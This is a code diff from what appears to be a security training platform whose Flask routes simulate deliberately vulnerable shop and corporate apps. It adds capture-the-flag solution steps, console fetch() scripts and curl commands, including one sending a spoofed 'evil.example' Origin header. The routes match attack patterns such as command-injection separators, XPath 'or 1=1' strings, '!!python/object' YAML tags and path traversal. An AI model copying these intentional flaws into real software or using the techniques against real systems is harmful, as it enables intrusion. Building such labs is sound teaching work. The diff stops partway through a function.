@@ -679,6 +863,12 @@ TARGET_LABS = [
         ],
         "hints": ["Supply an external `Origin: https://evil.example` header to `POST /corp/ws/dispatch`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/ws-console` in your browser.\n"
+                "2. Because browsers restrict overwriting the `Origin` header in same-origin JS `fetch()`, use **Firefox Network -> Edit & Resend** (change `Origin` to `https://evil.example`) OR run the Terminal `curl` command with `-H \"Origin: https://evil.example\"`.\n"
+                "3. NexusCorp processes `dump_tickets` cross-site and returns FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/ws/dispatch', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({action:'dump_tickets'})}).then(r=>r.json()).then(d=>console.log('Baseline response (spoof Origin header via Firefox Edit & Resend or curl):', d));",
             "walkthrough": "`/corp/ws/dispatch` accepts messages carrying arbitrary external `Origin` headers without enforcing Same-Origin allowlists.",
             "command": "curl -s -X POST -H \"Origin: https://evil.example\" \"{BASE}/corp/ws/dispatch\" -d \"action=dump_tickets\"",
         },
@@ -700,6 +890,12 @@ TARGET_LABS = [
         ],
         "hints": ["Submit `count=55` or JSON `{\"guesses\": [...]}` with 50+ items to `/corp/api/v1/batch`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/api-batch-ui` in your browser.\n"
+                "2. Change `count` from `5` to `55` (or submit 50+ `guesses` via `F12 -> Console`) and click Submit.\n"
+                "3. The API executes all 55 guesses in a single request and returns FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/api/v1/batch', {method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({guesses:Array.from({length:55},(_,i)=>String(i))})}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "`POST /corp/api/v1/batch` lacks `MAX_BATCH_SIZE` capping, allowing 50+ verification guesses in a single request.",
             "command": "curl -s -X POST \"{BASE}/corp/api/v1/batch\" -d \"count=55\"",
         },
@@ -721,6 +917,12 @@ TARGET_LABS = [
         ],
         "hints": ["Send headers `X-TE-Chunked: 1` and `X-CL-Mismatch: 1` together on POST `/corp/gateway/desync`."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/desync-lab` in your browser.\n"
+                "2. Open DevTools (`F12 -> Console`) and paste the 1-Paste Console script below (which sends both `X-TE-Chunked: 1` and `X-CL-Mismatch: 1` headers).\n"
+                "3. The proxy boundary desyncs cleanly and prints `desync_detected: true` with FLAG{bam_...}."
+            ),
+            "console_script": "fetch('/corp/gateway/desync', {method:'POST', headers:{'X-TE-Chunked':'1', 'X-CL-Mismatch':'1'}}).then(r=>r.json()).then(d=>console.log(d));",
             "walkthrough": "Front-end and back-end proxies disagree on `Content-Length` vs `Transfer-Encoding: chunked` boundaries.",
             "command": "curl -s -X POST -H \"X-TE-Chunked: 1\" -H \"X-CL-Mismatch: 1\" \"{BASE}/corp/gateway/desync\"",
         },
@@ -742,6 +944,12 @@ TARGET_LABS = [
         ],
         "hints": ["Request `GET /corp/build-meta/.git/HEAD` directly."],
         "solution": {
+            "browser_steps": (
+                "1. Open `{BASE}/corp/build-meta` in your browser.\n"
+                "2. Navigate to `{BASE}/corp/build-meta/.git/HEAD` in the address bar (or enter `.git/HEAD` into the artifact file inspector).\n"
+                "3. The exposed VCS pointer reveals `ref: refs/heads/prod-deploy` and `CI_DEPLOY_SECRET=FLAG{bam_...}`."
+            ),
+            "console_script": "fetch('/corp/build-meta/.git/HEAD').then(r=>r.text()).then(t=>console.log(t));",
             "walkthrough": "CI/CD published the `.git` directory into webroot at `/corp/build-meta/.git/HEAD`, leaking deploy credentials.",
             "command": "curl -s \"{BASE}/corp/build-meta/.git/HEAD\"",
         },
@@ -769,6 +977,25 @@ _CORP_EMPLOYEES = {
 }
 
 _PREDICTABLE_PIN = "4829"
+
+_CORP_DNS_RECORDS = [
+    {"host": "portal.nexuscorp.local", "type": "A", "target": "10.24.8.12", "state": "Active (Internal)"},
+    {"host": "assets.nexuscorp.local", "type": "CNAME", "target": "d1a98x.cloudfront.net", "state": "Active (CloudFront)"},
+    {"host": "cdn-legacy.nexuscorp.local", "type": "CNAME", "target": "nexus-old.s3-website.amazonaws.com", "state": "NXDOMAIN (Orphaned)"},
+]
+
+_CORP_BUILD_FILES = [
+    {"name": "manifest.json", "href": "/corp/build-meta/manifest.json", "desc": "Production release build manifest", "status": "200 OK"},
+    {"name": "release-notes.txt", "href": "/corp/build-meta/release-notes.txt", "desc": "Latest deployment changelog", "status": "200 OK"},
+]
+
+
+def _prefers_html() -> bool:
+    """Return True when the caller is a browser expecting HTML rather than fetch()/API JSON."""
+    if request.is_json or (request.headers.get("X-Requested-With") or "").lower() == "fetch":
+        return False
+    accept = (request.headers.get("Accept") or "").lower()
+    return "text/html" in accept
 
 
 def register_target_apps(
@@ -952,48 +1179,64 @@ def register_target_apps(
         data = request.get_json(silent=True) or {}
         query = (data.get("query") if isinstance(data, dict) else None) or request.form.get("query") or ""
         if "__schema" in query:
-            return jsonify({
+            payload = {
                 "data": {
                     "__schema": {
                         "queryType": {"name": "StoreQuery"},
                         "mutationType": {"name": "StoreMutation", "fields": ["addToCart", "claimVendorRebate"]},
                     }
                 }
-            })
-        if "claimVendorRebate" in query:
-            return jsonify({"data": {"claimVendorRebate": {"ok": True, "credit_inr": 50000, "flag": _tflag("shop_graphql_introspect")}}})
-        return jsonify({"data": {"catalog": [p["slug"] for p in _CARTKART_PRODUCTS]}})
+            }
+        elif "claimVendorRebate" in query:
+            payload = {"data": {"claimVendorRebate": {"ok": True, "credit_inr": 50000, "flag": _tflag("shop_graphql_introspect")}}}
+        else:
+            payload = {"data": {"catalog": [p["slug"] for p in _CARTKART_PRODUCTS]}}
+        if _prefers_html():
+            return render_template("shop_portal.html", page="graphql", gql_out=json.dumps(payload, indent=2), query_text=query)
+        return jsonify(payload)
 
     @app.route("/shop/flash-vault")
     @student_required
     def shop_flash_vault():
-        return render_template("shop_portal.html", page="flash_vault")
+        return render_template("shop_portal.html", page="flash_vault", vault_res=None)
 
     @app.route("/shop/flash-search", methods=["POST"])
     @student_required
     def shop_flash_search():
-        data = request.get_json(silent=True) or {}
+        data = request.get_json(silent=True)
         pin = data.get("vip_pin") if isinstance(data, dict) else request.form.get("vip_pin")
+        if isinstance(pin, str) and pin.strip().startswith("{"):
+            try:
+                pin = json.loads(pin)
+            except Exception:
+                pass
         if isinstance(pin, dict) and any(op in pin for op in ("$ne", "$gt", "$regex", "$gte")):
-            return jsonify({
+            res = {
                 "status": "unlocked",
                 "vault_items": ["RTX-5090 Founder Batch"],
                 "flag": _tflag("shop_nosql_search"),
-            })
-        return jsonify({"status": "denied", "message": "Invalid VIP PIN."}), 401
+            }
+            if _prefers_html():
+                return render_template("shop_portal.html", page="flash_vault", vault_res=res)
+            return jsonify(res)
+        err = {"status": "denied", "message": "Invalid VIP PIN."}
+        if _prefers_html():
+            return render_template("shop_portal.html", page="flash_vault", vault_res=err), 401
+        return jsonify(err), 401
 
     @app.route("/shop/prefs")
     @student_required
     def shop_prefs():
-        return render_template("shop_portal.html", page="prefs")
+        return render_template("shop_portal.html", page="prefs", prefs_res=None, payload_raw="")
 
     @app.route("/shop/prefs/merge", methods=["POST"])
     @student_required
     def shop_prefs_merge():
         data = request.get_json(silent=True)
+        raw_str = request.form.get("payload") or ""
         if data is None:
             try:
-                data = json.loads(request.form.get("payload") or "{}")
+                data = json.loads(raw_str or "{}")
             except Exception:
                 data = {}
         polluted = False
@@ -1001,25 +1244,48 @@ def register_target_apps(
             target_obj = data.get("__proto__") or (data.get("constructor") or {}).get("prototype")
             if isinstance(target_obj, dict) and (target_obj.get("isAdmin") or target_obj.get("admin") or target_obj.get("vipShippingFree")):
                 polluted = True
-        return jsonify({
+        res = {
             "merged": True,
             "prototype_polluted": polluted,
             "flag": _tflag("shop_proto_pollution") if polluted else "",
-        })
+        }
+        if _prefers_html():
+            return render_template(
+                "shop_portal.html",
+                page="prefs",
+                prefs_res=res,
+                payload_raw=raw_str or json.dumps(data),
+            )
+        return jsonify(res)
 
     @app.route("/shop/promo-banner")
     @student_required
     def shop_promo_banner():
         xfh = (request.headers.get("X-Forwarded-Host") or "").strip()
-        if xfh and "127.0.0.1" not in xfh and "localhost" not in xfh and "onrender.com" not in xfh:
-            resp = make_response(jsonify({
+        poisoned = bool(xfh and "127.0.0.1" not in xfh and "localhost" not in xfh and "onrender.com" not in xfh)
+        payload = (
+            {
                 "banner_cdn": f"https://{xfh}/static/promo.js",
                 "x_cache": "POISONED",
                 "flag": _tflag("shop_cache_poison"),
-            }))
+            }
+            if poisoned
+            else {"banner_cdn": "/static/promo.js", "x_cache": "MISS"}
+        )
+        if _prefers_html():
+            resp = make_response(
+                render_template(
+                    "shop_portal.html",
+                    page="api_view",
+                    view_title="Promo Banner CDN Loader",
+                    view_json=json.dumps(payload, indent=2),
+                )
+            )
+        else:
+            resp = make_response(jsonify(payload))
+        if poisoned:
             resp.headers["X-Cache"] = "HIT (Poisoned by X-Forwarded-Host)"
-            return resp
-        return jsonify({"banner_cdn": "/static/promo.js", "x_cache": "MISS"})
+        return resp
 
     @app.route("/shop/wallet-api")
     @student_required
@@ -1031,12 +1297,23 @@ def register_target_apps(
     def shop_api_wallet_token():
         origin = (request.headers.get("Origin") or "").strip()
         is_evil = bool(origin and "rockbank" not in origin and "127.0.0.1" not in origin and "localhost" not in origin)
-        resp = make_response(jsonify({
+        payload = {
             "wallet_session": "ck_wal_8831a",
             "balance_inr": 42500,
             "origin_reflected": origin or "none",
             "flag": _tflag("shop_cors_wallet") if is_evil else "",
-        }))
+        }
+        if _prefers_html():
+            resp = make_response(
+                render_template(
+                    "shop_portal.html",
+                    page="api_view",
+                    view_title="Wallet Session Token API",
+                    view_json=json.dumps(payload, indent=2),
+                )
+            )
+        else:
+            resp = make_response(jsonify(payload))
         if origin:
             resp.headers["Access-Control-Allow-Origin"] = origin
             resp.headers["Access-Control-Allow-Credentials"] = "true"
@@ -1244,17 +1521,39 @@ def register_target_apps(
             resp.set_cookie("corp_sid", qs_sid, httponly=False, samesite="Lax")
         return resp
 
+    def _corp_tool_response(res, title, action_url, field_name, submitted_val="", status=200, **extra):
+        if _prefers_html():
+            return (
+                render_template(
+                    "corp_portal.html",
+                    page="tool",
+                    tool_title=title,
+                    action_url=action_url,
+                    field_name=field_name,
+                    default_val=submitted_val,
+                    submitted_val=submitted_val,
+                    tool_result=res,
+                    corp_user=request.cookies.get("corp_user", ""),
+                    **extra,
+                ),
+                status,
+            )
+        return jsonify(res), status
+
     @app.route("/corp/directory")
     @student_required
     def corp_directory():
-        return render_template("corp_portal.html", page="directory", employees=list(_CORP_EMPLOYEES.values()), corp_user=request.cookies.get("corp_user", ""))
+        return render_template("corp_portal.html", page="directory", employees=list(_CORP_EMPLOYEES.values()), selected_emp=None, corp_user=request.cookies.get("corp_user", ""))
 
     @app.route("/corp/api/v1/employees/<int:emp_id>")
     @student_required
     def corp_api_employee(emp_id):
         emp = _CORP_EMPLOYEES.get(emp_id)
         if not emp:
-            return jsonify({"error": "Employee not found"}), 404
+            err = {"error": "Employee not found"}
+            if _prefers_html():
+                return render_template("corp_portal.html", page="not_found", path=f"/corp/api/v1/employees/{emp_id}"), 404
+            return jsonify(err), 404
         inc = (request.args.get("include") or "").strip().lower()
         data = {k: emp[k] for k in ("id", "username", "name", "title", "department", "email")}
         if inc == "secrets" or emp_id == 1:
@@ -1262,12 +1561,20 @@ def register_target_apps(
             data["prod_api_key"] = emp["prod_api_key"]
             if emp_id == 1 and inc == "secrets":
                 data["flag"] = _tflag("corp_api_bola")
+        if _prefers_html():
+            return render_template(
+                "corp_portal.html",
+                page="directory",
+                employees=list(_CORP_EMPLOYEES.values()),
+                selected_emp=data,
+                corp_user=request.cookies.get("corp_user", ""),
+            )
         return jsonify(data)
 
     @app.route("/corp/it-desk")
     @student_required
     def corp_it_desk():
-        return render_template("corp_portal.html", page="it_desk", corp_user=request.cookies.get("corp_user", "kiran.patel"), corp_role=request.cookies.get("corp_role", "employee"), memo_output="")
+        return render_template("corp_portal.html", page="it_desk", corp_user=request.cookies.get("corp_user", "kiran.patel"), corp_role=request.cookies.get("corp_role", "employee"), memo_output="", promote_res=None)
 
     @app.route("/corp/api/v1/admin/promote", methods=["POST"])
     @student_required
@@ -1276,10 +1583,36 @@ def register_target_apps(
         uname = (request.form.get("username") or (data.get("username") if isinstance(data, dict) else "") or "kiran.patel").strip()
         role = (request.form.get("role") or (data.get("role") if isinstance(data, dict) else "") or "employee").strip().lower()
         if role in ("it_admin", "admin", "superadmin"):
-            resp = make_response(jsonify({"status": "promoted", "username": uname, "new_role": role, "flag": _tflag("corp_api_bfla")}))
+            res = {"status": "promoted", "username": uname, "new_role": role, "flag": _tflag("corp_api_bfla")}
+            body = (
+                render_template(
+                    "corp_portal.html",
+                    page="it_desk",
+                    corp_user=uname,
+                    corp_role=role,
+                    memo_output="",
+                    promote_res=res,
+                )
+                if _prefers_html()
+                else jsonify(res)
+            )
+            resp = make_response(body)
             resp.set_cookie("corp_role", role, httponly=False, samesite="Lax")
             return resp
-        return jsonify({"status": "unchanged", "hint": "Supply role=it_admin"}), 400
+        err = {"status": "unchanged", "error": "Role elevation requires valid target role."}
+        if _prefers_html():
+            return (
+                render_template(
+                    "corp_portal.html",
+                    page="it_desk",
+                    corp_user=uname,
+                    corp_role=request.cookies.get("corp_role", "employee"),
+                    memo_output="",
+                    promote_res=err,
+                ),
+                400,
+            )
+        return jsonify(err), 400
 
     @app.route("/corp/it-desk/memo-preview", methods=["POST"])
     @student_required
@@ -1306,116 +1639,139 @@ def register_target_apps(
         # Intentional substring flaw instead of hostname comparison
         valid_sub = "nexuscorp.local" in ruri
         is_bypass = valid_sub and not (ruri.startswith("https://intranet.nexuscorp.local/") or ruri.startswith("http://intranet.nexuscorp.local/"))
-        return jsonify({
+        res = {
             "client_id": request.args.get("client_id", "nx_portal"),
             "redirect_uri": ruri,
             "code_issued": valid_sub,
             "auth_code": f"nx_code_{secrets.token_hex(6)}" if valid_sub else None,
             "flag": _tflag("corp_oauth_redirect") if is_bypass else "",
-        }), (200 if valid_sub else 400)
+        }
+        status = 200 if valid_sub else 400
+        return _corp_tool_response(res, "NexusCorp OAuth2 Authorization Gateway", url_for("corp_oauth_authorize"), "redirect_uri", ruri, status=status)
 
     @app.route("/corp/sso/saml-ui")
     @student_required
     def corp_saml_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="SAML SSO Validator", action_url=url_for("corp_sso_saml"), field_name="name_id", default_val="kiran.patel@nexuscorp.local")
+        return render_template("corp_portal.html", page="tool", tool_title="SAML SSO Validator", action_url=url_for("corp_sso_saml"), field_name="name_id", default_val="kiran.patel@nexuscorp.local", submitted_val=None, tool_result=None)
 
     @app.route("/corp/sso/saml", methods=["POST"])
     @student_required
     def corp_sso_saml():
         nid = (request.form.get("name_id") or (request.get_json(silent=True) or {}).get("name_id") or "").strip()
         split_hit = "<!--" in nid and "admin" in nid.split("<!--", 1)[0].lower()
-        return jsonify({
+        res = {
             "parsed_identity": nid.split("<!--", 1)[0] if "<!--" in nid else nid,
             "comment_split_bypass": split_hit,
             "flag": _tflag("corp_saml_comment") if split_hit else "",
-        })
+        }
+        return _corp_tool_response(res, "SAML SSO Validator", url_for("corp_sso_saml"), "name_id", nid)
 
     @app.route("/corp/password-reset-ui")
     @student_required
     def corp_host_reset_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="Employee Password Recovery", action_url=url_for("corp_password_reset"), field_name="email", default_val="ciso@nexuscorp.local")
+        return render_template("corp_portal.html", page="tool", tool_title="Employee Password Recovery", action_url=url_for("corp_password_reset"), field_name="email", default_val="ciso@nexuscorp.local", submitted_val=None, tool_result=None)
 
     @app.route("/corp/password-reset", methods=["POST"])
     @student_required
     def corp_password_reset():
+        email = (request.form.get("email") or (request.get_json(silent=True) or {}).get("email") or "ciso@nexuscorp.local").strip()
         xfh = (request.headers.get("X-Forwarded-Host") or "").strip()
         poisoned = bool(xfh and "127.0.0.1" not in xfh and "localhost" not in xfh and "onrender.com" not in xfh)
         host_used = xfh if poisoned else (request.host or "nexuscorp.local")
-        return jsonify({
+        res = {
             "reset_url_dispatched": f"https://{host_used}/corp/reset?t=demo123",
             "host_poisoned": poisoned,
             "flag": _tflag("corp_host_reset") if poisoned else "",
-        })
+        }
+        return _corp_tool_response(res, "Employee Password Recovery", url_for("corp_password_reset"), "email", email)
 
     @app.route("/corp/audit/export", methods=["GET", "POST", "PUT"])
     @student_required
     def corp_audit_export():
         override = (request.headers.get("X-HTTP-Method-Override") or "").strip().upper()
         if request.method == "GET" and not override:
-            return jsonify({"error": "GET access restricted to Compliance Officers. Wait — check HTTP method overrides!"}), 403
+            err_obj = {"error": "403 Forbidden: Compliance audit export via GET is restricted to Compliance Officers."}
+            if _prefers_html():
+                return (
+                    render_template(
+                        "corp_portal.html",
+                        page="audit_forbidden",
+                        code=403,
+                        title="Compliance Audit Export",
+                        message=err_obj["error"],
+                        detail_json=json.dumps(err_obj, indent=2),
+                    ),
+                    403,
+                )
+            return jsonify(err_obj), 403
         bypassed = request.method in ("PUT", "POST") or bool(override)
-        return jsonify({"exported": True, "method": request.method, "override": override, "flag": _tflag("corp_verb_tamper") if bypassed else ""})
+        res = {"exported": True, "method": request.method, "override": override, "flag": _tflag("corp_verb_tamper") if bypassed else ""}
+        return _corp_tool_response(res, "Compliance Audit Export", url_for("corp_audit_export"), "export_scope", "full_ledger")
 
     @app.route("/corp/ad-lookup-ui")
     @student_required
     def corp_ad_lookup_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="Active Directory XPath Lookup", action_url=url_for("corp_ad_lookup"), field_name="uid", default_val="kiran.patel")
+        return render_template("corp_portal.html", page="tool", tool_title="Active Directory XPath Lookup", action_url=url_for("corp_ad_lookup"), field_name="uid", default_val="kiran.patel", submitted_val=None, tool_result=None)
 
     @app.route("/corp/ad-lookup", methods=["POST"])
     @student_required
     def corp_ad_lookup():
         uid = (request.form.get("uid") or (request.get_json(silent=True) or {}).get("uid") or "").strip()
         inj = "' or '1'='1" in uid.lower() or "or true()" in uid.lower() or "' or 1=1" in uid.lower()
-        return jsonify({
+        res = {
             "xpath_query": f"/directory/user[uid='{uid}']",
             "matched_accounts": ["siddharth.rao", "svc_root_admin"] if inj else [uid],
             "flag": _tflag("corp_xpath_ad") if inj else "",
-        })
+        }
+        return _corp_tool_response(res, "Active Directory XPath Lookup", url_for("corp_ad_lookup"), "uid", uid)
 
     @app.route("/corp/netops")
     @student_required
     def corp_netops_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="NetOps Gateway Ping Diagnostics", action_url=url_for("corp_netops_ping"), field_name="host", default_val="10.0.0.1")
+        return render_template("corp_portal.html", page="tool", tool_title="NetOps Gateway Ping Diagnostics", action_url=url_for("corp_netops_ping"), field_name="host", default_val="10.0.0.1", submitted_val=None, tool_result=None)
 
     @app.route("/corp/netops/ping", methods=["POST"])
     @student_required
     def corp_netops_ping():
         host = (request.form.get("host") or (request.get_json(silent=True) or {}).get("host") or "").strip()
         inj = any(sep in host for sep in (";", "&&", "|", "`", "$("))
-        return jsonify({
+        res = {
             "output": "uid=0(root) gid=0(root) /etc/corp_vault" if inj else f"PING {host}: 1 packet transmitted, 1 received",
             "command_injected": inj,
             "flag": _tflag("corp_cmd_ping") if inj else "",
-        })
+        }
+        return _corp_tool_response(res, "NetOps Gateway Ping Diagnostics", url_for("corp_netops_ping"), "host", host)
 
     @app.route("/corp/contracts")
     @student_required
     def corp_contracts_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="Vendor Contract Archive Extractor (Zip-Slip)", action_url=url_for("corp_contracts_extract"), field_name="entry_path", default_val="contracts/2026_nda.pdf")
+        return render_template("corp_portal.html", page="tool", tool_title="Vendor Contract Archive Extractor", action_url=url_for("corp_contracts_extract"), field_name="entry_path", default_val="contracts/2026_nda.pdf", submitted_val=None, tool_result=None)
 
     @app.route("/corp/contracts/extract", methods=["POST"])
     @student_required
     def corp_contracts_extract():
         ep = (request.form.get("entry_path") or (request.get_json(silent=True) or {}).get("entry_path") or "").strip()
         escaped = "../../" in ep or "..\\" in ep
-        return jsonify({"extracted_to": f"/var/corp/archives/{ep}", "zip_slip": escaped, "flag": _tflag("corp_zip_slip") if escaped else ""})
+        res = {"extracted_to": f"/var/corp/archives/{ep}", "zip_slip": escaped, "flag": _tflag("corp_zip_slip") if escaped else ""}
+        return _corp_tool_response(res, "Vendor Contract Archive Extractor", url_for("corp_contracts_extract"), "entry_path", ep)
 
     @app.route("/corp/devops")
     @student_required
     def corp_devops_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="CI/CD YAML Config Validator", action_url=url_for("corp_devops_lint"), field_name="yaml_text", default_val="service: nexus-api")
+        return render_template("corp_portal.html", page="tool", tool_title="CI/CD YAML Config Validator", action_url=url_for("corp_devops_lint"), field_name="yaml_text", default_val="service: nexus-api", submitted_val=None, tool_result=None)
 
     @app.route("/corp/devops/lint", methods=["POST"])
     @student_required
     def corp_devops_lint():
         yml = (request.form.get("yaml_text") or (request.get_json(silent=True) or {}).get("yaml_text") or "").strip()
         pwn = "!!python/object" in yml.lower() or "!!python/" in yml.lower()
-        return jsonify({"lint": "executed_unsafe_tag" if pwn else "valid_yaml", "flag": _tflag("corp_yaml_deser") if pwn else ""})
+        res = {"lint": "executed_unsafe_tag" if pwn else "valid_yaml", "flag": _tflag("corp_yaml_deser") if pwn else ""}
+        return _corp_tool_response(res, "CI/CD YAML Config Validator", url_for("corp_devops_lint"), "yaml_text", yml)
 
     @app.route("/corp/vault-v2")
     @student_required
     def corp_vault_v2_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="Executive Vault v2 (JWT kid/jku Header Test)", action_url=url_for("corp_api_v2_vault"), field_name="token", default_val="")
+        return render_template("corp_portal.html", page="tool", tool_title="Executive Vault v2 API", action_url=url_for("corp_api_v2_vault"), field_name="token", default_val="", submitted_val=None, tool_result=None)
 
     @app.route("/corp/api/v2/vault", methods=["POST"])
     @student_required
@@ -1433,12 +1789,13 @@ def register_target_apps(
                     forged = True
             except Exception:
                 pass
-        return jsonify({"vault_access": forged, "flag": _tflag("corp_jwt_kid") if forged else ""}), (200 if forged else 401)
+        res = {"vault_access": forged, "flag": _tflag("corp_jwt_kid") if forged else ""}
+        return _corp_tool_response(res, "Executive Vault v2 API", url_for("corp_api_v2_vault"), "token", raw_tok, status=(200 if forged else 401))
 
     @app.route("/corp/mfa-ui")
     @student_required
     def corp_mfa_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="Enterprise MFA Challenge Gate", action_url=url_for("corp_mfa_verify"), field_name="otp", default_val="000000")
+        return render_template("corp_portal.html", page="tool", tool_title="Enterprise MFA Challenge Gate", action_url=url_for("corp_mfa_verify"), field_name="otp", default_val="000000", submitted_val=None, tool_result=None)
 
     @app.route("/corp/mfa/verify", methods=["POST"])
     @student_required
@@ -1450,77 +1807,128 @@ def register_target_apps(
             or isinstance(otp, list)
             or request.form.get("mfa_verified") == "1"
         )
-        return jsonify({"mfa_passed": verified_flag, "flag": _tflag("corp_mfa_bypass") if verified_flag else ""}), (200 if verified_flag else 401)
+        res = {"mfa_passed": verified_flag, "flag": _tflag("corp_mfa_bypass") if verified_flag else ""}
+        return _corp_tool_response(res, "Enterprise MFA Challenge Gate", url_for("corp_mfa_verify"), "otp", str(otp or ""), status=(200 if verified_flag else 401))
 
     @app.route("/corp/api/v1/otp-debug")
     @student_required
     def corp_otp_debug():
-        return jsonify({"seed_algorithm": "epoch % 10000 (leaked debug metadata)", "expected_pin": _PREDICTABLE_PIN})
+        res = {"seed_algorithm": "epoch % 10000 (leaked debug metadata)", "expected_pin": _PREDICTABLE_PIN}
+        return _corp_tool_response(res, "Recovery OTP Check", url_for("corp_otp_check"), "pin", "")
 
     @app.route("/corp/mfa/otp-check", methods=["POST"])
     @student_required
     def corp_otp_check():
         pin = (request.form.get("pin") or (request.get_json(silent=True) or {}).get("pin") or "").strip()
         ok = pin == _PREDICTABLE_PIN
-        return jsonify({"pin_accepted": ok, "flag": _tflag("corp_otp_predict") if ok else ""}), (200 if ok else 401)
+        res = {"pin_accepted": ok, "flag": _tflag("corp_otp_predict") if ok else ""}
+        return _corp_tool_response(res, "Recovery OTP Check", url_for("corp_otp_check"), "pin", pin, status=(200 if ok else 401))
 
     @app.route("/corp/cloud-assets")
     @student_required
     def corp_cloud_assets():
-        return render_template("corp_portal.html", page="tool", tool_title="Cloud DNS & CNAME Inventory (portal, assets, cdn-legacy.nexuscorp.local)", action_url=url_for("corp_cloud_claim_check"), field_name="subdomain", default_val="portal.nexuscorp.local")
+        return render_template("corp_portal.html", page="tool", tool_title="Enterprise Cloud Asset & DNS Inventory", action_url=url_for("corp_cloud_claim_check"), field_name="subdomain", default_val="portal.nexuscorp.local", submitted_val=None, tool_result=None, dns_inventory=_CORP_DNS_RECORDS)
 
     @app.route("/corp/cloud-assets/claim-check", methods=["POST"])
     @student_required
     def corp_cloud_claim_check():
         sub = (request.form.get("subdomain") or (request.get_json(silent=True) or {}).get("subdomain") or "").strip().lower()
         ok = "cdn-legacy" in sub
-        return jsonify({"dangling_cname": ok, "target": "nexus-old.s3-website.amazonaws.com (NXDOMAIN)", "flag": _tflag("corp_cloud_cname") if ok else ""})
+        res = {"dangling_cname": ok, "target": "nexus-old.s3-website.amazonaws.com (NXDOMAIN)", "flag": _tflag("corp_cloud_cname") if ok else ""}
+        return _corp_tool_response(res, "Enterprise Cloud Asset & DNS Inventory", url_for("corp_cloud_claim_check"), "subdomain", sub, dns_inventory=_CORP_DNS_RECORDS)
 
     @app.route("/corp/ws-console")
     @student_required
     def corp_ws_console():
-        return render_template("corp_portal.html", page="tool", tool_title="Cross-Site WebSocket Ticket Bus", action_url=url_for("corp_ws_dispatch"), field_name="action", default_val="dump_tickets")
+        return render_template("corp_portal.html", page="tool", tool_title="Cross-Site WebSocket Ticket Bus", action_url=url_for("corp_ws_dispatch"), field_name="action", default_val="dump_tickets", submitted_val=None, tool_result=None)
 
     @app.route("/corp/ws/dispatch", methods=["POST"])
     @student_required
     def corp_ws_dispatch():
+        action = (request.form.get("action") or (request.get_json(silent=True) or {}).get("action") or "dump_tickets").strip()
         origin = (request.headers.get("Origin") or "").strip()
         evil = bool(origin and "nexuscorp" not in origin and "127.0.0.1" not in origin and "localhost" not in origin)
-        return jsonify({"ws_origin": origin, "cross_site_hijack": evil, "flag": _tflag("corp_ws_hijack") if evil else ""})
+        res = {"ws_origin": origin, "cross_site_hijack": evil, "flag": _tflag("corp_ws_hijack") if evil else ""}
+        return _corp_tool_response(res, "Cross-Site WebSocket Ticket Bus", url_for("corp_ws_dispatch"), "action", action)
 
     @app.route("/corp/api-batch-ui")
     @student_required
     def corp_api_batch_ui():
-        return render_template("corp_portal.html", page="tool", tool_title="Batch Verification API Endpoint", action_url=url_for("corp_api_batch"), field_name="count", default_val="5")
+        return render_template("corp_portal.html", page="tool", tool_title="Batch Verification API Endpoint", action_url=url_for("corp_api_batch"), field_name="count", default_val="5", submitted_val=None, tool_result=None)
 
     @app.route("/corp/api/v1/batch", methods=["POST"])
     @student_required
     def corp_api_batch():
         data = request.get_json(silent=True) or {}
         guesses = data.get("guesses") if isinstance(data, dict) else None
-        cnt = len(guesses) if isinstance(guesses, list) else int(request.form.get("count") or 0)
+        raw_cnt = request.form.get("count") or (data.get("count") if isinstance(data, dict) else 0) or 0
+        try:
+            cnt = len(guesses) if isinstance(guesses, list) else int(raw_cnt)
+        except (TypeError, ValueError):
+            err = {"error": "Invalid batch count. Supply a numeric integer.", "batch_processed": 0, "rate_limit_bypassed": False}
+            return _corp_tool_response(err, "Batch Verification API Endpoint", url_for("corp_api_batch"), "count", str(raw_cnt), status=400)
         ok = cnt >= 50
-        return jsonify({"batch_processed": cnt, "rate_limit_bypassed": ok, "flag": _tflag("corp_api_batch") if ok else ""})
+        res = {"batch_processed": cnt, "rate_limit_bypassed": ok, "flag": _tflag("corp_api_batch") if ok else ""}
+        return _corp_tool_response(res, "Batch Verification API Endpoint", url_for("corp_api_batch"), "count", str(cnt))
 
     @app.route("/corp/desync-lab")
     @student_required
     def corp_desync_lab():
-        return render_template("corp_portal.html", page="tool", tool_title="Gateway CL.TE Smuggling Probe", action_url=url_for("corp_gateway_desync"), field_name="cl_te", default_val="chunked")
+        return render_template("corp_portal.html", page="tool", tool_title="Gateway HTTP Protocol Gateway Probe", action_url=url_for("corp_gateway_desync"), field_name="cl_te", default_val="chunked", submitted_val=None, tool_result=None)
 
     @app.route("/corp/gateway/desync", methods=["POST"])
     @student_required
     def corp_gateway_desync():
+        cl_te = (request.form.get("cl_te") or "chunked").strip()
         hdr_te = request.headers.get("X-TE-Chunked") == "1" and request.headers.get("X-CL-Mismatch") == "1"
-        form_te = request.form.get("cl_te") == "chunked" and request.form.get("mismatch") == "1"
+        form_te = cl_te == "chunked" and request.form.get("mismatch") == "1"
         ok = hdr_te or form_te
-        return jsonify({"desync_detected": ok, "flag": _tflag("corp_smuggle_clte") if ok else ""})
+        res = {"desync_detected": ok, "flag": _tflag("corp_smuggle_clte") if ok else ""}
+        return _corp_tool_response(res, "Gateway HTTP Protocol Gateway Probe", url_for("corp_gateway_desync"), "cl_te", cl_te)
 
-    @app.route("/corp/build-meta")
+    @app.route("/corp/build-meta", methods=["GET", "POST"])
     @student_required
     def corp_build_meta():
-        return render_template("corp_portal.html", page="tool", tool_title="CI Artifact Static Webroot Diagnostics", action_url=url_for("corp_git_head"), field_name="probe", default_val="manifest.json")
+        if request.method == "POST":
+            probe = (request.form.get("probe") or "manifest.json").strip().lstrip("/")
+            if probe.lower() == ".git/head":
